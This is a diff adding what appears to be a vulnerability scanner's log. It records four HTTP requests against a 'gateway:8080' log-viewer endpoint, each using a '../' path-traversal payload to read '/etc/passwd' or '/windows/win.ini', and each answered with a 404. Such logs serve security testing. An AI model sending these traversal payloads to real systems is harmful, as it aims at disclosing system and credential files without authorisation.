@@ -1,0 +1,80 @@
+[cluster-fd1509565cee5b0ac779fde406745bd1274716873b4d663b4026a969cf18b633] Dumped HTTP request for http://gateway:8080/manage/log/view?filename=/windows/win.ini&base=../../../../../../../../../../
+
+
+GET /manage/log/view?filename=/windows/win.ini&base=../../../../../../../../../../ HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Windows NT 6.1; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/73.0.3683.75 Safari/537.36
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+
+[cluster-fd1509565cee5b0ac779fde406745bd1274716873b4d663b4026a969cf18b633] Dumped HTTP response http://gateway:8080/manage/log/view?filename=/windows/win.ini&base=../../../../../../../../../../
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 146
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:08.676+00:00","path":"/manage/log/view","status":404,"error":"Not Found","message":null,"requestId":"3cc4f74f-422"}
+[cluster-fd1509565cee5b0ac779fde406745bd1274716873b4d663b4026a969cf18b633] Dumped HTTP request for http://gateway:8080/log/view?filename=/windows/win.ini&base=../../../../../../../../../../
+
+
+GET /log/view?filename=/windows/win.ini&base=../../../../../../../../../../ HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Safari/605.3.17
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+
+[cluster-fd1509565cee5b0ac779fde406745bd1274716873b4d663b4026a969cf18b633] Dumped HTTP response http://gateway:8080/log/view?filename=/windows/win.ini&base=../../../../../../../../../../
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 139
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:08.755+00:00","path":"/log/view","status":404,"error":"Not Found","message":null,"requestId":"ba1355e8-429"}
+[cluster-fd1509565cee5b0ac779fde406745bd1274716873b4d663b4026a969cf18b633] Dumped HTTP request for http://gateway:8080/manage/log/view?filename=/etc/passwd&base=../../../../../../../../../../
+
+
+GET /manage/log/view?filename=/etc/passwd&base=../../../../../../../../../../ HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Ubuntu; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+
+[cluster-fd1509565cee5b0ac779fde406745bd1274716873b4d663b4026a969cf18b633] Dumped HTTP response http://gateway:8080/manage/log/view?filename=/etc/passwd&base=../../../../../../../../../../
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 146
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:08.766+00:00","path":"/manage/log/view","status":404,"error":"Not Found","message":null,"requestId":"14d1d14b-438"}
+[cluster-fd1509565cee5b0ac779fde406745bd1274716873b4d663b4026a969cf18b633] Dumped HTTP request for http://gateway:8080/log/view?filename=/etc/passwd&base=../../../../../../../../../../
+
+
+GET /log/view?filename=/etc/passwd&base=../../../../../../../../../../ HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Fedora; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/129.0.0.0 Safari/537.36
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+
+[cluster-fd1509565cee5b0ac779fde406745bd1274716873b4d663b4026a969cf18b633] Dumped HTTP response http://gateway:8080/log/view?filename=/etc/passwd&base=../../../../../../../../../../
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 139
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:08.771+00:00","path":"/log/view","status":404,"error":"Not Found","message":null,"requestId":"4372078c-445"}
